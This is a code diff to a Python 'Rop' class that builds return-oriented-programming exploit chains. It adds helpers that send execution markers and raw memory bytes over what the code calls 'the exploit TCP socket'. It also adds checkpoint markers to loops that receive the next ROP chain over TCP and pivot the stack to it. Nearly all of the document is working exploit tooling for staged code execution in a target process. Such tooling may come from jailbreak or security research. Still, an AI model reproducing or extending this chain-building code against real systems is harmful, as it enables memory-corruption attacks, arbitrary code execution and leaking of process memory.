@@ -179,6 +179,7 @@ class Rop:
         self.conn_fd_loc = conn_fd_loc if conn_fd_loc is not None else N + N_OFF_CONN_FD
         self.buf = bytearray()
         self._links = []
+        self._tcp_markers = []
         self._has_ending = False
 
     def pos(self): return len(self.buf)
@@ -254,6 +255,17 @@ class Rop:
         slot = self.pos() + 8
         self.pop_rdi(0)
         self.call_n(N_SENDNOTIF)
+        return slot
+    def notif_tcp_later(self, tag8):
+        """Emit an 8-byte execution marker over TCP. Resolved by build()."""
+        assert len(tag8) == 8
+        slot = self.tcp_send(8)
+        self._tcp_markers.append((slot, tag8))
+        return slot
+    def tcp_send_addr(self, addr, length):
+        """Send `length` raw bytes from `addr` over the exploit TCP socket."""
+        slot = self.tcp_send(length)
+        self.set(slot, addr)
         return slot
     def sleep(self, us): self.align(); self.pop_rdi(us); self.call_n(N_PLT_USLEEP)
 
@@ -442,7 +454,8 @@ class Rop:
         self.set(_mcpy_dst, self.addr(_tcp_fd))
         return buf_slot
 
-    def reload_loop(self, dest, size=0x10000, conn_fd_loc=None, pre_sleep_us=0):
+    def reload_loop(self, dest, size=0x10000, conn_fd_loc=None, pre_sleep_us=0,
+                    pre_pivot_marker=None):
         """Read next ROP chain from TCP and pivot to it.
         dest: address to read the new chain into (and pivot to).
         pre_sleep_us: microseconds to sleep before read(), giving TCP time
@@ -485,6 +498,9 @@ class Rop:
         self.pop_rcx(MSG_WAITALL)                 # flags → R10
         self.qw(self.LK_base + LK['clean_syscall'])
 
+        if pre_pivot_marker is not None:
+            self.notif_tcp_later(pre_pivot_marker)
+
         # pivot to new chain (dest has [+0x38]=new_rsp from wrap())
         pivot_slot = self.pos() + 8
         self.pop_rdi(0)
@@ -497,7 +513,8 @@ class Rop:
         self._has_ending = True
         return rsi_recv, pivot_slot
 
-    def reload_loop_selected(self, size=0x10000, conn_fd_loc=None):
+    def reload_loop_selected(self, size=0x10000, conn_fd_loc=None,
+                             checkpoint_prefix=None):
         """Reload at an address received from the host into this chain's data.
 
         The caller places an 8-byte address after the terminal reload code and
@@ -519,9 +536,12 @@ class Rop:
                 self.pop_rsi(0)
                 self.pop_rdx(8)
             self.call_n(N_PLT_MEMCPY)
+            if checkpoint_prefix is not None:
+                self.notif_tcp_later(checkpoint_prefix + b'MCPY%d ' % (_ + 1))
 
         recv_slot, pivot_slot = self.reload_loop(
-            0, size=size, conn_fd_loc=conn_fd_loc)
+            0, size=size, conn_fd_loc=conn_fd_loc,
+            pre_pivot_marker=(checkpoint_prefix + b'PRECV ') if checkpoint_prefix else None)
         self.set(dest_slots[0], self.addr(recv_slot))
         self.set(dest_slots[1], self.addr(pivot_slot))
         return source_slots
@@ -578,6 +598,8 @@ class Rop:
     def build(self, auto_ending=True):
         if auto_ending and not self._has_ending:
             self.exit_thread()
+        for slot, tag in self._tcp_markers:
+            self.set(slot, self.addr(self.place(tag)))
         for s, t in self._links:
             struct.pack_into('<Q', self.buf, s, self.addr(t))
         self.validate()
